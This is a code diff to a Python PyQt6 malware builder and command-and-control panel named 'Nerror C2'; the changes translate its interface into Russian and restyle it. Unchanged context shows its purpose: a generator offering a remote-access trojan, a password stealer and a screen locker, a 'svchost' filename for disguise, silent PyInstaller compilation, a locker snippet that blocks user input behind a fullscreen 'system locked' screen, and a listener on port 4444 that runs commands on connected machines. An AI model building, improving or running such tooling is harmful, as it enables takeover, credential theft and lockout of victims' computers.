@@ -6,9 +6,8 @@ import socket
 import threading
 from PyQt6.QtWidgets import (QApplication, QMainWindow, QWidget, QVBoxLayout, QHBoxLayout,
                              QLabel, QLineEdit, QPushButton, QComboBox, QTabWidget,
-                             QTextEdit, QListWidget, QMessageBox)
-from PyQt6.QtCore import Qt, pyqtSignal
-from PyQt6.QtGui import QFont
+                             QTextEdit, QListWidget, QMessageBox, QGraphicsOpacityEffect)
+from PyQt6.QtCore import Qt, pyqtSignal, QPropertyAnimation, QEasingCurve
 
 # --- СТИЛИ (HACKER TERMINAL) ---
 STYLE = """
@@ -25,8 +24,9 @@ QTabWidget::pane {
 QTabBar::tab {
     background: #000000;
     color: #008800;
-    padding: 10px 20px;
+    padding: 12px 25px;
     border: 1px solid #008800;
+    font-size: 15px;
 }
 QTabBar::tab:selected {
     color: #00ff00;
@@ -37,7 +37,8 @@ QLineEdit, QComboBox, QTextEdit, QListWidget {
     background-color: #050505;
     border: 1px solid #00ff00;
     color: #00ff00;
-    padding: 5px;
+    padding: 8px;
+    border-radius: 2px;
     selection-background-color: #00ff00;
     selection-color: #000000;
 }
@@ -45,17 +46,24 @@ QPushButton {
     background-color: #000000;
     border: 1px solid #00ff00;
     color: #00ff00;
-    padding: 10px;
+    padding: 12px;
     font-weight: bold;
+    font-size: 15px;
     text-transform: uppercase;
+    border-radius: 2px;
 }
 QPushButton:hover {
     background-color: #00ff00;
     color: #000000;
 }
+QPushButton:pressed {
+    background-color: #008800;
+    color: #ffffff;
+}
 QLabel {
     font-weight: bold;
     color: #00ff00;
+    font-size: 15px;
 }
 """
 
@@ -64,33 +72,48 @@ class NerrorAllInOne(QMainWindow):
 
     def __init__(self):
         super().__init__()
-        self.setWindowTitle("Nerror C2 // Root Access Granted")
-        self.resize(900, 600)
+        self.setWindowTitle("Nerror C2 // Root Access")
+        self.resize(950, 650)
         self.setStyleSheet(STYLE)
 
         self.clients = {}
         self.selected_client = None
 
-        tabs = QTabWidget()
+        self.tabs = QTabWidget()
         self.builder_tab = QWidget()
         self.server_tab = QWidget()
 
         self.init_builder_ui()
         self.init_server_ui()
 
-        tabs.addTab(self.builder_tab, "[ PAYLOAD BUILDER ]")
-        tabs.addTab(self.server_tab, "[ COMMAND & CONTROL ]")
-        self.setCentralWidget(tabs)
+        self.tabs.addTab(self.builder_tab, "[ ГЕНЕРАТОР ВИРУСОВ ]")
+        self.tabs.addTab(self.server_tab, "[ ПАНЕЛЬ УПРАВЛЕНИЯ ]")
+        self.tabs.currentChanged.connect(self.animate_tab_change)
+        self.setCentralWidget(self.tabs)
+
+    def animate_tab_change(self, index):
+        # Анимация плавного появления вкладки
+        current_widget = self.tabs.widget(index)
+        effect = QGraphicsOpacityEffect(current_widget)
+        current_widget.setGraphicsEffect(effect)
+        self.anim = QPropertyAnimation(effect, b"opacity")
+        self.anim.setDuration(300)
+        self.anim.setStartValue(0)
+        self.anim.setEndValue(1)
+        self.anim.setEasingCurve(QEasingCurve.Type.InOutQuad)
+        self.anim.start()
 
     def init_builder_ui(self):
         layout = QVBoxLayout()
-        title = QLabel(">> NERROR PAYLOAD GENERATOR <<")
+        layout.setSpacing(15)
+
+        title = QLabel(">> ГЕНЕРАТОР ВРЕДОНОСНОГО ПО (ROOT)")
         title.setAlignment(Qt.AlignmentFlag.AlignCenter)
-        title.setStyleSheet("font-size: 20px; color: #00ff00; border: 1px solid #00ff00; padding: 10px;")
+        title.setStyleSheet("font-size: 22px; color: #00ff00; border: 1px solid #00ff00; padding: 15px;")
         layout.addWidget(title)
 
         self.name_entry = QLineEdit()
-        self.name_entry.setPlaceholderText("Enter filename (e.g. svchost):")
+        self.name_entry.setPlaceholderText("Имя файла (например, svchost):")
         layout.addWidget(self.name_entry)
 
         self.os_combo = QComboBox()
@@ -98,25 +121,27 @@ class NerrorAllInOne(QMainWindow):
         layout.addWidget(self.os_combo)
 
         self.payload_combo = QComboBox()
-        self.payload_combo.addItems(["RAT (Remote Access)", "Stealer (Credentials)", "Winlocker (Ransomware)"])
+        self.payload_combo.addItems(["RAT (Удаленный доступ)", "Stealer (Кража паролей)", "Winlocker (Блокировщик)"])
         layout.addWidget(self.payload_combo)
 
         self.ip_entry = QLineEdit()
-        self.ip_entry.setPlaceholderText("Enter C2 IP Address:")
+        self.ip_entry.setPlaceholderText("IP-адрес вашего C2 сервера:")
         layout.addWidget(self.ip_entry)
 
-        build_btn = QPushButton("> COMPILE PAYLOAD <")
+        build_btn = QPushButton(">>> СОБРАТЬ ФАЙЛ <<<")
         build_btn.clicked.connect(self.build_payload)
         layout.addWidget(build_btn)
 
+        layout.addStretch()
         self.builder_tab.setLayout(layout)
 
     def init_server_ui(self):
         layout = QHBoxLayout()
+        layout.setSpacing(15)
 
         # Левая панель
         left_layout = QVBoxLayout()
-        left_layout.addWidget(QLabel(">> ACTIVE SESSIONS:"))
+        left_layout.addWidget(QLabel(">> АКТИВНЫЕ СЕССИИ:"))
         self.client_list = QListWidget()
         self.client_list.itemClicked.connect(self.select_client)
         left_layout.addWidget(self.client_list)
@@ -124,7 +149,7 @@ class NerrorAllInOne(QMainWindow):
 
         # Правая панель
         right_layout = QVBoxLayout()
-        right_layout.addWidget(QLabel(">> REMOTE TERMINAL:"))
+        right_layout.addWidget(QLabel(">> УДАЛЕННЫЙ ТЕРМИНАЛ:"))
         self.console = QTextEdit()
         self.console.setReadOnly(True)
         right_layout.addWidget(self.console)
@@ -135,7 +160,7 @@ class NerrorAllInOne(QMainWindow):
         self.cmd_input.returnPressed.connect(self.send_command)
         cmd_layout.addWidget(self.cmd_input)
 
-        send_btn = QPushButton("EXECUTE")
+        send_btn = QPushButton("ВЫПОЛНИТЬ")
         send_btn.clicked.connect(self.send_command)
         cmd_layout.addWidget(send_btn)
         right_layout.addLayout(cmd_layout)
@@ -153,7 +178,7 @@ class NerrorAllInOne(QMainWindow):
         ip = self.ip_entry.text()
 
         if not ip:
-            QMessageBox.warning(self, "ERROR", "C2 IP is required.")
+            QMessageBox.warning(self, "ОШИБКА", "Введите IP!")
             return
 
         os.makedirs("build_temp", exist_ok=True)
@@ -173,16 +198,16 @@ class NerrorAllInOne(QMainWindow):
             with open(payload_file, "w", encoding="utf-8") as f:
                 f.write(final_code)
 
-            QMessageBox.information(self, "COMPILING", "Injecting payload... Please wait.")
+            QMessageBox.information(self, "СБОРКА", "Компилируем EXE, подождите...")
 
             try:
                 cmd = f"py -m PyInstaller --onefile --noconsole --name {filename} {payload_file}"
                 subprocess.run(cmd, shell=True, check=True)
-                QMessageBox.information(self, "SUCCESS", f"Payload generated: dist/{filename}.exe")
+                QMessageBox.information(self, "УСПЕХ", f"Файл {filename}.exe готов в папке dist!")
             except Exception as e:
-                QMessageBox.critical(self, "ERROR", f"Compilation failed: {e}")
+                QMessageBox.critical(self, "ОШИБКА", f"Ошибка компиляции: {e}")
         else:
-            QMessageBox.information(self, "ANDROID", "APK generation is not supported in this version.")
+            QMessageBox.information(self, "ANDROID", "Сборка APK не поддерживается.")
 
     def get_winlocker(self):
         return """
@@ -191,7 +216,7 @@ ctypes.windll.user32.BlockInput(True)
 root = tk.Tk()
 root.attributes("-fullscreen", True)
 root.configure(bg="black")
-tk.Label(root, text="SYSTEM LOCKED", fg="red", bg="black", font=("Consolas", 50, "bold")).pack(expand=True)
+tk.Label(root, text="СИСТЕМА ЗАБЛОКИРОВАНА", fg="red", bg="black", font=("Consolas", 50, "bold")).pack(expand=True)
 root.mainloop()
 """
 
@@ -250,7 +275,7 @@ if __name__ == "__main__":
         server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         server.bind(("0.0.0.0", 4444))
         server.listen(5)
-        self.console.append("[*] Listening on port 4444...")
+        self.console.append("[*] Ожидание подключений на порту 4444...")
         
         while True:
             client, addr = server.accept()
@@ -259,11 +284,11 @@ if __name__ == "__main__":
     def add_client(self, ip, client_socket):
         self.clients[ip] = client_socket
         self.client_list.addItem(ip)
-        self.console.append(f"[+] Connection established: {ip}")
+        self.console.append(f"[+] Установлено соединение: {ip}")
 
     def select_client(self, item):
         self.selected_client = item.text()
-        self.console.append(f"[*] Session selected: {self.selected_client}")
+        self.console.append(f"[*] Выбрана цель: {self.selected_client}")
 
     def send_command(self):
         if not self.selected_client:
@@ -277,7 +302,7 @@ if __name__ == "__main__":
             response = sock.recv(4096).decode('utf-8', errors='ignore')
             self.console.append(response)
         except Exception as e:
-            self.console.append(f"[!] Error: {e}")
+            self.console.append(f"[!] Ошибка: {e}")
 
 if __name__ == "__main__":
     app = QApplication(sys.argv)
